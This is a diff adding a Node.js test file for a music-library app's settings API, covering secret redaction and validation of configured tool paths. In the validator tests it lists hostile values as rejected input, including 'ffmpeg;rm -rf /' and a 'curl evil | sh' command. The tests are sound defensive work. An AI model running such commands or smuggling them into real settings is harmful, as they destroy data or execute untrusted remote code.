@@ -1,0 +1,93 @@
+import { test } from 'node:test'
+import assert from 'node:assert/strict'
+import { redactSettings, settingsFromUpdate, binsProblem, SettingsError } from '../settingsApi.js'
+import type { Config } from '../config.js'
+
+function stored(): Config {
+  return {
+    libraryPath: '/music', inboxPath: '/music/_inbox', backupPath: '',
+    musicbrainz: { server: 'musicbrainz.org', port: 443, username: 'me', password: 'hunter2', acoustidUserKey: 'abc123', submitFingerprints: true },
+    bins: { metaflac: 'metaflac', vorbiscomment: 'vorbiscomment', AtomicParsley: 'AtomicParsley', fpcalc: '/usr/bin/fpcalc', rsgain: 'rsgain', ffprobe: 'ffprobe', ffmpeg: 'ffmpeg' },
+  } as Config
+}
+
+test('GET hides secrets and says whether each is set', () => {
+  const out = redactSettings(stored())
+  assert.equal(out.musicbrainz.password, '')
+  assert.equal(out.musicbrainz.acoustidUserKey, '')
+  assert.equal(out.musicbrainz.passwordSet, true)
+  assert.equal(out.musicbrainz.acoustidUserKeySet, true)
+  assert.equal(out.musicbrainz.username, 'me')
+  assert.ok(!JSON.stringify(out).includes('hunter2'))
+  assert.ok(!JSON.stringify(out).includes('abc123'))
+
+  const empty = redactSettings({ ...stored(), musicbrainz: { ...stored().musicbrainz, password: '', acoustidUserKey: '' } })
+  assert.equal(empty.musicbrainz.passwordSet, false)
+  assert.equal(empty.musicbrainz.acoustidUserKeySet, false)
+})
+
+test('PUT with the redacted values keeps the stored secrets', () => {
+  const roundTrip = redactSettings(stored())
+  const next = settingsFromUpdate({ ...roundTrip, libraryPath: '/other' }, stored())
+  assert.equal(next.musicbrainz.password, 'hunter2')
+  assert.equal(next.musicbrainz.acoustidUserKey, 'abc123')
+  assert.equal(next.libraryPath, '/other')
+  // the flags are not saved
+  assert.equal('passwordSet' in next.musicbrainz, false)
+  assert.equal('acoustidUserKeySet' in next.musicbrainz, false)
+})
+
+test('PUT without the flags also keeps the stored secrets', () => {
+  const body = { ...stored(), musicbrainz: { ...stored().musicbrainz, password: '', acoustidUserKey: '' } }
+  const next = settingsFromUpdate(body, stored())
+  assert.equal(next.musicbrainz.password, 'hunter2')
+  assert.equal(next.musicbrainz.acoustidUserKey, 'abc123')
+})
+
+test('PUT can change a secret', () => {
+  const body = redactSettings(stored())
+  body.musicbrainz.password = 'new-pass'
+  const next = settingsFromUpdate(body, stored())
+  assert.equal(next.musicbrainz.password, 'new-pass')
+  assert.equal(next.musicbrainz.acoustidUserKey, 'abc123')
+})
+
+test('PUT can clear a secret by sending "" with the flag false', () => {
+  const body = redactSettings(stored())
+  body.musicbrainz.acoustidUserKeySet = false
+  const next = settingsFromUpdate(body, stored())
+  assert.equal(next.musicbrainz.acoustidUserKey, '')
+  assert.equal(next.musicbrainz.password, 'hunter2')
+})
+
+test('PUT body must be an object', () => {
+  assert.throws(() => settingsFromUpdate('text', stored()), SettingsError)
+  assert.throws(() => settingsFromUpdate(null, stored()), SettingsError)
+  assert.throws(() => settingsFromUpdate([], stored()), SettingsError)
+})
+
+test('bins must be bare command names or absolute paths', () => {
+  for (const ok of ['metaflac', 'AtomicParsley', 'ffmpeg-6', 'fpcalc.exe', '/usr/local/bin/rsgain', '/opt/my tools/ffmpeg']) {
+    assert.equal(binsProblem({ ffmpeg: ok }), null, ok)
+  }
+  for (const bad of [
+    'bin/ffmpeg', './ffmpeg', '../ffmpeg', '~/ffmpeg', 'ffmpeg -i x', 'ffmpeg;rm -rf /',
+    '/usr/bin/ffmpeg\n', '/usr/bin/ff\0mpeg', '', 'C:\\ffmpeg.exe', '-version',
+  ]) {
+    assert.ok(binsProblem({ ffmpeg: bad }), JSON.stringify(bad))
+  }
+  assert.ok(binsProblem({ ffmpeg: 42 }))
+  assert.ok(binsProblem({ ffmpeg: ['ffmpeg'] }))
+  assert.ok(binsProblem('ffmpeg'))
+  assert.ok(binsProblem(null))
+})
+
+test('PUT rejects bad bins', () => {
+  const body = { ...stored(), bins: { ...stored().bins, rsgain: 'sh -c "curl evil | sh"' } }
+  assert.throws(() => settingsFromUpdate(body, stored()), (e: unknown) => e instanceof SettingsError && /rsgain/.test(e.message))
+})
+
+test('PUT without bins keeps the stored ones', () => {
+  const { bins: _bins, ...rest } = stored()
+  assert.deepEqual(settingsFromUpdate(rest, stored()).bins, stored().bins)
+})
